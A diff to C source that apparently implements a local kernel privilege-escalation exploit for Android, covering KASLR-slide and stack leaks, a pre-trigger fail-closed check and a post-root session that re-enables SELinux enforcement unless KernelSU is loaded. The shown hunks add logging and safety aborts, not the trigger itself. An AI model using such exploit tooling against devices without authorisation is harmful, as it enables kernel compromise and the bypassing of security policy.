@@ -646,6 +646,12 @@ static int leak_slide(void)
     g_slide_second = second;
     g_slide_samples = n;
     g_slide_bs = bs;
+    {
+        /* Durable decision numbers: gl12.out is zeroed by a panic. */
+        char sb[96];
+        snprintf(sb, sizeof(sb), "anchor-sample best=%d second=%d n=%d", best, second, n);
+        mark(sb);
+    }
     if (best < 8 || (second > 0 && best < second * 3)) {
         mark("w-anchor-sample-weak");
         printf("[!] slide sample unusable (best=%d second=%d of %d samples, hard floor 3x)\n",
@@ -688,17 +694,33 @@ static int leak_slide_adaptive(void)
             if (attempt > 1)
                 printf("[+] anchor accepted on re-sample %d (%.2fx best=%d second=%d)\n",
                        attempt, ratio, g_slide_best, g_slide_second);
+            {
+                char sb[96];
+                snprintf(sb, sizeof(sb), "anchor-accepted attempt=%d agree=%d", attempt, agree);
+                mark(sb);
+            }
             return 1;
         }
         if (agree >= 2 && g_slide_best >= (int)(g_slide_samples * 0.5) && ratio >= 3.0) {
             printf("[+] anchor accepted on agreement %d/%d (best=%d second=%d samples=%d %.2fx)\n",
                    agree, attempt, g_slide_best, g_slide_second, g_slide_samples, ratio);
+            {
+                char sb[96];
+                snprintf(sb, sizeof(sb), "anchor-accepted attempt=%d agree=%d", attempt, agree);
+                mark(sb);
+            }
             return 1;
         }
         printf("[~] anchor marginal on attempt %d (best=%d second=%d samples=%d %.2fx agree=%d)\n",
                attempt, g_slide_best, g_slide_second, g_slide_samples, ratio, agree);
     }
     mark("w-anchor-resample-disagree");
+    {
+        char sb[96];
+        snprintf(sb, sizeof(sb), "anchor-refused best=%d second=%d n=%d agree=%d",
+                 g_slide_best, g_slide_second, g_slide_samples, agree);
+        mark(sb);
+    }
     printf("[!] anchor re-sample never converged (best=%d second=%d samples=%d agree=%d)\n",
            g_slide_best, g_slide_second, g_slide_samples, agree);
     return 0;
@@ -1207,6 +1229,16 @@ static void leak_own_stack(void)
     if (n < 2200 || best < 2100) {
         printf("[!] W stack evidence too sparse (n=%d votes=%d) - aborting before trigger\n", n, best);
         mark("w-stack-weak-fail-closed");
+        g_stack_base = 0;
+        return;
+    }
+    /* alpha.7 trial-02 (boot 082d842c) panicked at stage-1 pre-trigger with
+     * n == NS (8192): the perf ring held more samples than this collector
+     * takes, so the vote was computed from a truncated sample set.  Fail
+     * closed on that geometry instead of triggering. */
+    if (n >= NS) {
+        printf("[!] W stack sample capped (n=%d votes=%d) - aborting before trigger\n", n, best);
+        mark("w-stack-capped-fail-closed");
         g_stack_base = 0;
         return;
     }
@@ -2439,6 +2471,29 @@ int main(int argc, char **argv)
                 if (!strcmp(line, "exit")) break;
             }
             mark("session-eof");
+            /* Restore SELinux Enforcing at the end of a session that did not
+             * load KernelSU.  The module keeps Permissive by design on 4.19
+             * (no u:r:ksu:s0 policy), so skip when it is loaded. */
+            {
+                static char kb[65536];
+                int kfd = open("/proc/modules", O_RDONLY);
+                ssize_t kn = kfd >= 0 ? read(kfd, kb, sizeof(kb) - 1) : -1;
+                int has_ksu = 0;
+                if (kfd >= 0) close(kfd);
+                if (kn > 0) { kb[kn] = 0; has_ksu = strstr(kb, "kernelsu") != NULL; }
+                if (has_ksu) {
+                    mark("enforce-restore-skipped-ksu");
+                } else {
+                    int wfd = open("/sys/fs/selinux/enforce", O_WRONLY);
+                    if (wfd >= 0) {
+                        ssize_t wr = write(wfd, "1", 1);
+                        close(wfd);
+                        mark(wr == 1 ? "enforce-restored" : "enforce-restore-failed");
+                    } else {
+                        mark("enforce-restore-open-failed");
+                    }
+                }
+            }
             mark("session-shutdown");
             _exit(0);
         }
